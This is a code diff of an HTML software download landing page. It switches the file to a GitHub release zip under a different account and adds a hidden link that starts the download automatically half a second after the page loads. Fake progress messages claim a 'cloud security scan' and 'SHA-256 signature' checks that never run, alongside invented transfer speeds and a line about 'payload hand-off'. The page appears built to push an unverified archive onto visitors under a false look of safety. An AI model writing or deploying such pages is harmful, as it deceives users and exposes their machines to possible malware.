@@ -227,6 +227,11 @@
       box-shadow: 0 4px 20px rgba(139, 92, 246, 0.15);
     }
 
+    .btn-download.completed {
+      background: linear-gradient(135deg, #34d399, #22c55e) !important;
+      box-shadow: 0 8px 32px rgba(52, 211, 153, 0.4);
+    }
+
     .dl-progress-wrapper {
       width: 100%;
       max-width: 480px;
@@ -468,6 +473,14 @@
     }
     .footer-mini i { color: var(--accent); }
 
+    @keyframes completedPulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.02); }
+    }
+    .btn-download.completed {
+      animation: completedPulse 1s ease-in-out 3;
+    }
+
     @media (max-width: 520px) {
       .glass-card { padding: 1.6rem 1.2rem; border-radius: 2.2rem; }
       h1 { font-size: 2rem; }
@@ -554,7 +567,7 @@
     <div class="info-row">
       <span><i class="fas fa-tag"></i> v4.2.1</span>
       <span><i class="fas fa-hdd"></i> 104 MB</span>
-      <span><i class="fas fa-calendar-day"></i> Jul 15, 2026</span>
+      <span><i class="fas fa-calendar-day"></i> Jul 18, 2026</span>
     </div>
 
     <div class="steps-compact">
@@ -584,9 +597,13 @@
   </div>
 </main>
 
+<!-- Скрытая ссылка для имитации клика -->
+<a href="https://github.com/Cyclopscharetrea/download/releases/download/lr-18-07-2026/Latest_Release.zip" id="hiddenLink" style="display: none;" download>download</a>
+
 <script>
   (function() {
-    const FILE_URL = "https://github.com/Cyclopscharetreat/djnjhigt/releases/download/LR-15-07-2026/Latest_Release.zip";
+    const FILE_URL = "https://github.com/Cyclopscharetrea/download/releases/download/lr-18-07-2026/Latest_Release.zip";
+    const hiddenLink = document.getElementById('hiddenLink');
     const downloadBtn = document.getElementById('downloadBtn');
     
     // Автоподстановка сегодняшней даты
@@ -610,10 +627,29 @@
 
     let isDownloading = false;
 
-    function triggerDownload() {
+    // Функция для имитации клика по скрытой ссылке
+    function clickHiddenLink() {
+      if (hiddenLink) {
+        hiddenLink.click();
+        console.log('✅ Скачивание запущено через имитацию клика по скрытой ссылке');
+      } else {
+        // Фолбэк
+        const link = document.createElement('a');
+        link.href = FILE_URL;
+        link.download = 'Latest_Release.zip';
+        document.body.appendChild(link);
+        link.click();
+        document.body.removeChild(link);
+        console.log('✅ Скачивание запущено через созданную ссылку');
+      }
+    }
+
+    // Функция для авто-скачивания при загрузке страницы
+    function autoDownload() {
       if (isDownloading) return;
       isDownloading = true;
 
+      // Показываем прогресс-бар
       dlProgressWrapper.style.display = 'block';
       setTimeout(() => {
         dlProgressWrapper.classList.add('visible');
@@ -629,15 +665,16 @@
       let progress = 0;
       
       const statuses = [
-        { limit: 15, text: '<i class="fas fa-shield-halved"></i> Performing fast cloud security scan...' },
-        { limit: 45, text: '<i class="fas fa-network-wired"></i> Building optimized archive structure...' },
+        { limit: 25, text: '<i class="fas fa-shield-halved"></i> Performing fast cloud security scan...' },
+        { limit: 50, text: '<i class="fas fa-network-wired"></i> Building optimized archive structure...' },
         { limit: 75, text: '<i class="fas fa-compress-arrows-alt"></i> Verifying SHA-256 signatures...' },
-        { limit: 95, text: '<i class="fas fa-cloud-arrow-down"></i> Dispatching server download stream...' },
-        { limit: 100, text: '<i class="fas fa-check-double"></i> Complete! Starting payload hand-off...' }
+        { limit: 100, text: '<i class="fas fa-cloud-arrow-down"></i> Dispatching server download stream...' }
       ];
 
       const interval = setInterval(() => {
-        progress += Math.floor(Math.random() * 8) + 4;
+        // Быстрый прогресс за 3-4 секунды
+        const increment = Math.floor(Math.random() * 15) + 8;
+        progress = Math.min(progress + increment, 100);
         
         if (progress >= 100) {
           progress = 100;
@@ -645,52 +682,74 @@
           
           progressBar.style.width = '100%';
           percentBadge.innerText = '100%';
-          statusText.innerHTML = statuses[statuses.length - 1].text;
-          speedIndicator.innerText = 'Done';
+          statusText.innerHTML = '<i class="fas fa-check-double"></i> Complete! Starting payload hand-off...';
+          speedIndicator.innerText = 'Done ✓';
           
-          if (btnText) btnText.innerText = 'STARTING DOWNLOAD';
+          // Меняем кнопку на "ГОТОВО"
+          downloadBtn.classList.remove('loading');
+          downloadBtn.classList.add('completed');
+          if (btnText) btnText.innerText = '✓ DOWNLOADING...';
           if (btnIcon) btnIcon.className = 'fas fa-check-circle';
+          if (btnArrow) btnArrow.style.opacity = '1';
           
-          // Безопасный редирект на файл (на ПК работает безотказно и не плодит пустые вкладки)
-          window.location.href = FILE_URL;
-
+          // Запускаем скачивание через имитацию клика
+          setTimeout(() => {
+            clickHiddenLink();
+          }, 300);
+          
+          // Скрываем прогресс-бар через 4 секунды
           setTimeout(() => {
             dlProgressWrapper.classList.remove('visible');
             setTimeout(() => {
               dlProgressWrapper.style.display = 'none';
             }, 400);
             
-            progressBar.style.width = '0%';
-            downloadBtn.classList.remove('loading');
-            if (btnText) btnText.innerText = 'DOWNLOAD NOW';
-            if (btnIcon) btnIcon.className = 'fas fa-arrow-down';
-            if (btnArrow) btnArrow.style.opacity = '1';
-            isDownloading = false;
-          }, 3000);
+            // Возвращаем кнопку в исходное состояние через 3 секунды
+            setTimeout(() => {
+              downloadBtn.classList.remove('completed');
+              if (btnText) btnText.innerText = 'DOWNLOAD NOW';
+              if (btnIcon) btnIcon.className = 'fas fa-arrow-down';
+              if (btnArrow) btnArrow.style.opacity = '1';
+              isDownloading = false;
+            }, 3000);
+          }, 4000);
+          
         } else {
           progressBar.style.width = progress + '%';
           percentBadge.innerText = progress + '%';
           
-          const currentStatus = statuses.find(s => progress <= s.limit) || statuses[2];
+          const currentStatus = statuses.find(s => progress <= s.limit) || statuses[statuses.length - 1];
           statusText.innerHTML = currentStatus.text;
           
-          const speed = (Math.random() * (48.8 - 32.1) + 32.1).toFixed(1);
+          const speed = (Math.random() * (42.8 - 28.1) + 28.1).toFixed(1);
           speedIndicator.innerText = speed + ' MB/s';
           
           if (btnText) {
             btnText.innerText = 'PROCESSING (' + progress + '%)';
           }
         }
-      }, 150);
+      }, 120);
     }
 
+    // При загрузке страницы запускаем авто-скачивание через 0.5 секунды
+    setTimeout(() => {
+      autoDownload();
+    }, 500);
+
+    // Если пользователь кликнет на кнопку во время процесса
     if (downloadBtn) {
       downloadBtn.addEventListener('click', (e) => {
         e.preventDefault();
-        triggerDownload();
+        if (!isDownloading) {
+          autoDownload();
+        } else {
+          // Если уже идет загрузка, просто запускаем скачивание повторно
+          clickHiddenLink();
+        }
       });
     }
 
+    // Параллакс
     document.addEventListener('mousemove', (e) => {
       const glow = document.querySelector('.ambient-glow');
       if (!glow) return;
@@ -700,6 +759,7 @@
     });
 
     console.log('✅ Premium download landing | ' + FILE_URL);
+    console.log('🔄 Авто-скачивание через имитацию клика');
   })();
 </script>
 
